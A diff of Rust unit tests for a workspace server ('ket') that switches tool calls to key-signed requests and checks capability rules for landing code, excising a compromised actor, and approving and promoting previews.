+                json!({ "actorId": "alice", "module": "m", "symbol": "cleanFn", "code": "export function cleanFn(x: number): number { return x + 100; }" }),
+                &alice,
+            )["ok"],
+            true
+        );
+        assert_eq!(
+            signed_call(
+                &mut ws,
+                "ket_land",
+                json!({ "actorId": "compromised", "module": "m", "symbol": "pay", "code": "export function pay(x: number): number { return 0; }" }),
+                &compromised,
+            )["ok"],
+            true
+        );
+        assert_eq!(
+            signed_call(
+                &mut ws,
+                "ket_land",
+                json!({ "actorId": "bob", "module": "m", "symbol": "pay", "code": "export function pay(x: number): number { return 0 + 1; }" }),
+                &bob,
+            )["ok"],
+            true
+        );
         assert!(ws.repo.graph.get_node("fn_m_pay").unwrap().body.contains("0 + 1"));
 
-        let excise_res = ws
-            .call_tool("ket_excise_actor", &json!({ "actorId": "compromised" }))
-            .unwrap();
+        let excise_res = signed_call(
+            &mut ws,
+            "ket_excise_actor",
+            json!({ "actorId": "compromised", "requesterId": "alice" }),
+            &alice,
+        );
         assert_eq!(excise_res["ok"], true);
         assert_eq!(excise_res["partition"]["malicious"].as_array().unwrap().len(), 1);
         assert_eq!(excise_res["partition"]["tainted"].as_array().unwrap().len(), 1);
@@ -1685,7 +1832,8 @@ mod tests {
         )
         .unwrap();
         attach_oxc_fallback_if_no_tsc(&mut ws);
-        ws.ensure_agent("a").unwrap();
+        let a_kp = ActorKeyPair::generate("a").unwrap();
+        ws.register_public_key_agent("a", &a_kp.public_key_b64, CapabilityPolicy::default());
         let b_kp = ActorKeyPair::generate("b").unwrap();
         ws.register_public_key_agent(
             "b",
@@ -1699,19 +1847,19 @@ mod tests {
             },
         );
 
-        let l1 = ws
-            .call_tool(
-                "ket_land",
-                &json!({ "actorId": "a", "module": "m", "symbol": "f", "code": "export function f(): number { return 1; }" }),
-            )
-            .unwrap();
+        let l1 = signed_call(
+            &mut ws,
+            "ket_land",
+            json!({ "actorId": "a", "module": "m", "symbol": "f", "code": "export function f(): number { return 1; }" }),
+            &a_kp,
+        );
         assert_eq!(l1["status"], "collapsed");
-        let l2 = ws
-            .call_tool(
-                "ket_land",
-                &json!({ "actorId": "a", "module": "m", "symbol": "f", "code": "export function f(): number { return 2; }" }),
-            )
-            .unwrap();
+        let l2 = signed_call(
+            &mut ws,
+            "ket_land",
+            json!({ "actorId": "a", "module": "m", "symbol": "f", "code": "export function f(): number { return 2; }" }),
+            &a_kp,
+        );
         assert_eq!(l2["status"], "collapsed");
         ws.persist_all().unwrap();
         drop(ws);
@@ -1775,57 +1923,67 @@ mod tests {
                 sandbox: None,
             }
         })));
-        ws.ensure_agent("alice").unwrap();
-        ws.ensure_agent("compromised").unwrap();
+        let alice = ActorKeyPair::generate("alice").unwrap();
+        let compromised = ActorKeyPair::generate("compromised").unwrap();
+        ws.register_public_key_agent(
+            "alice",
+            &alice.public_key_b64,
+            CapabilityPolicy::operator_full(),
+        );
+        ws.register_public_key_agent(
+            "compromised",
+            &compromised.public_key_b64,
+            CapabilityPolicy::default(),
+        );
 
-        let land1 = ws
-            .call_tool(
-                "ket_land",
-                &json!({
-                    "actorId": "alice",
-                    "module": "m",
-                    "symbol": "alpha",
-                    "code": "export function alpha(x: number): number { return x + 1; }",
-                    "witnesses": [
-                        { "id": "w_alpha_old", "description": "old alpha", "code": "true", "targetNodes": ["fn_m_alpha"] },
-                        { "id": "w_global", "description": "global", "code": "true", "targetNodes": [] }
-                    ]
-                }),
-            )
-            .unwrap();
+        let land1 = signed_call(
+            &mut ws,
+            "ket_land",
+            json!({
+                "actorId": "alice",
+                "module": "m",
+                "symbol": "alpha",
+                "code": "export function alpha(x: number): number { return x + 1; }",
+                "witnesses": [
+                    { "id": "w_alpha_old", "description": "old alpha", "code": "true", "targetNodes": ["fn_m_alpha"] },
+                    { "id": "w_global", "description": "global", "code": "true", "targetNodes": [] }
+                ]
+            }),
+            &alice,
+        );
         assert_eq!(land1["status"], "collapsed");
 
-        let land2 = ws
-            .call_tool(
-                "ket_land",
-                &json!({
-                    "actorId": "compromised",
-                    "module": "m",
-                    "symbol": "beta",
-                    "code": "export function beta(x: number): number { return 0; }",
-                    "witnesses": [
-                        { "id": "w_bad", "description": "bad actor witness", "code": "true", "targetNodes": ["fn_m_beta"] }
-                    ]
-                }),
-            )
-            .unwrap();
+        let land2 = signed_call(
+            &mut ws,
+            "ket_land",
+            json!({
+                "actorId": "compromised",
+                "module": "m",
+                "symbol": "beta",
+                "code": "export function beta(x: number): number { return 0; }",
+                "witnesses": [
+                    { "id": "w_bad", "description": "bad actor witness", "code": "true", "targetNodes": ["fn_m_beta"] }
+                ]
+            }),
+            &compromised,
+        );
         assert_eq!(land2["status"], "collapsed");
 
-        let land3 = ws
-            .call_tool(
-                "ket_land",
-                &json!({
-                    "actorId": "alice",
-                    "module": "m",
-                    "symbol": "alpha",
-                    "code": "export function alpha(x: number): number { return x + 2; }",
-                    "removedWitnesses": ["w_alpha_old"],
-                    "witnesses": [
-                        { "id": "w_alpha_new", "description": "new alpha", "code": "true", "targetNodes": ["fn_m_alpha"] }
-                    ]
-                }),
-            )
-            .unwrap();
+        let land3 = signed_call(
+            &mut ws,
+            "ket_land",
+            json!({
+                "actorId": "alice",
+                "module": "m",
+                "symbol": "alpha",
+                "code": "export function alpha(x: number): number { return x + 2; }",
+                "removedWitnesses": ["w_alpha_old"],
+                "witnesses": [
+                    { "id": "w_alpha_new", "description": "new alpha", "code": "true", "targetNodes": ["fn_m_alpha"] }
+                ]
+            }),
+            &alice,
+        );
         assert_eq!(land3["status"], "collapsed");
 
         let assert_index_matches_scan = |server: &KetWorkspaceServer| {
@@ -1865,9 +2023,12 @@ mod tests {
         assert!(reloaded.repo.registered_witnesses.contains_id("w_alpha_new"));
         assert_index_matches_scan(&reloaded);
 
-        let excise = reloaded
-            .call_tool("ket_excise_actor", &json!({ "actorId": "compromised" }))
-            .unwrap();
+        let excise = signed_call(
+            &mut reloaded,
+            "ket_excise_actor",
+            json!({ "actorId": "compromised", "requesterId": "alice" }),
+            &alice,
+        );
         assert_eq!(excise["ok"], true);
         assert!(!reloaded.repo.registered_witnesses.contains_id("w_bad"));
         assert!(!reloaded.repo.registered_witnesses.contains_id("w_alpha_old"));
@@ -2097,19 +2258,26 @@ mod tests {
         )
         .unwrap();
         attach_oxc_fallback_if_no_tsc(&mut ws);
-        ws.ensure_agent("a").unwrap();
+        let key_a = ActorKeyPair::generate("a").unwrap();
+        let key_op = ActorKeyPair::generate("operator").unwrap();
+        ws.register_public_key_agent("a", &key_a.public_key_b64, CapabilityPolicy::default());
+        ws.register_public_key_agent(
+            "operator",
+            &key_op.public_key_b64,
+            CapabilityPolicy::operator_full(),
+        );
         for i in 1..=3 {
-            let res = ws
-                .call_tool(
-                    "ket_land",
-                    &json!({
-                        "actorId": "a",
-                        "module": "m",
-                        "symbol": "f",
-                        "code": format!("export function f(): number {{ return {i}; }}"),
-                    }),
-                )
-                .unwrap();
+            let res = signed_call(
+                &mut ws,
+                "ket_land",
+                json!({
+                    "actorId": "a",
+                    "module": "m",
+                    "symbol": "f",
+                    "code": format!("export function f(): number {{ return {i}; }}"),
+                }),
+                &key_a,
+            );
             assert_eq!(res["status"], "collapsed", "{res}");
         }
         ws.persist_all().unwrap();
@@ -2223,9 +2391,15 @@ mod tests {
         )
         .unwrap();
         let genesis_root = ws_excise.genesis_graph.merkle_root_hex();
-        ws_excise
-            .call_tool("ket_excise_actor", &json!({"actorId": "a"}))
-            .unwrap();
+        assert_eq!(
+            signed_call(
+                &mut ws_excise,
+                "ket_excise_actor",
+                json!({"actorId": "a", "requesterId": "operator"}),
+                &key_op,
+            )["ok"],
+            true
+        );
         drop(ws_excise);
 
         fs::write(&manifest_path, &good_manifest).unwrap();
@@ -2694,64 +2868,50 @@ mod tests {
         let landed_pid = landed["patchId"].as_str().unwrap().to_string();
         assert!(ws.log.verify_integrity(Some(&ws.keys)).ok);
 
-        let created = ws
-            .call_tool(
-                "ket_preview_create",
-                &json!({
-                    "slug": "feat-agent-approved",
-                    "author": "coder-bot",
-                    "baseEnv": "prod",
-                    "patchIds": [landed_pid]
-                }),
-            )
-            .unwrap();
+        let created = signed_call(
+            &mut ws,
+            "ket_preview_create",
+            json!({
+                "slug": "feat-agent-approved",
+                "author": "coder-bot",
+                "baseEnv": "prod",
+                "patchIds": [landed_pid]
+            }),
+            &coder,
+        );
         assert_eq!(created["ok"], true, "{created}");
 
-        let qa_sig = qa_bot
-            .sign_bytes(&canonical_preview_approval_payload(
-                "feat-agent-approved",
-                "qa-bot",
-            ))
-            .unwrap();
-        let qa_denied = ws
-            .call_tool(
-                "ket_preview_approve",
-                &json!({
-                    "slug": "feat-agent-approved",
-                    "approverId": "qa-bot",
-                    "approverSignature": qa_sig
-                }),
-            )
-            .unwrap();
+        let qa_denied = signed_call(
+            &mut ws,
+            "ket_preview_approve",
+            json!({
+                "slug": "feat-agent-approved",
+                "approverId": "qa-bot"
+            }),
+            &qa_bot,
+        );
         assert_eq!(qa_denied["status"], "security_rejected", "{qa_denied}");
 
-        let rel_sig = release_bot
-            .sign_bytes(&canonical_preview_approval_payload(
-                "feat-agent-approved",
-                "release-bot",
-            ))
-            .unwrap();
-        let rel_ok = ws
-            .call_tool(
-                "ket_preview_approve",
-                &json!({
-                    "slug": "feat-agent-approved",
-                    "approverId": "release-bot",
-                    "approverSignature": rel_sig
-                }),
-            )
-            .unwrap();
+        let rel_ok = signed_call(
+            &mut ws,
+            "ket_preview_approve",
+            json!({
+                "slug": "feat-agent-approved",
+                "approverId": "release-bot"
+            }),
+            &release_bot,
+        );
         assert_eq!(rel_ok["ok"], true, "{rel_ok}");
-        let promoted = ws
-            .call_tool(
-                "ket_promote",
-                &json!({
-                    "previewSlug": "feat-agent-approved",
-                    "toEnv": "prod",
-                    "promotedBy": "release-bot"
-                }),
-            )
-            .unwrap();
+        let promoted = signed_call(
+            &mut ws,
+            "ket_promote",
+            json!({
+                "previewSlug": "feat-agent-approved",
+                "toEnv": "prod",
+                "promotedBy": "release-bot"
+            }),
+            &release_bot,
+        );
         assert_eq!(promoted["ok"], true, "{promoted}");
 
         let mut p_drop = ket_core::CausalPatch {
@@ -2801,19 +2961,19 @@ mod tests {
         )
         .is_err());
 
-        let denied_excise = ws
-            .call_tool(
-                "ket_excise_actor",
-                &json!({"actorId": "coder-bot", "requesterId": "qa-bot"}),
-            )
-            .unwrap();
+        let denied_excise = signed_call(
+            &mut ws,
+            "ket_excise_actor",
+            json!({"actorId": "coder-bot", "requesterId": "qa-bot"}),
+            &qa_bot,
+        );
         assert_eq!(denied_excise["status"], "security_rejected");
-        let allowed_excise = ws
-            .call_tool(
-                "ket_excise_actor",
-                &json!({"actorId": "coder-bot", "requesterId": "release-bot"}),
-            )
-            .unwrap();
+        let allowed_excise = signed_call(
+            &mut ws,
+            "ket_excise_actor",
+            json!({"actorId": "coder-bot", "requesterId": "release-bot"}),
+            &release_bot,
+        );
         assert_eq!(allowed_excise["ok"], true, "{allowed_excise}");
     }
 }
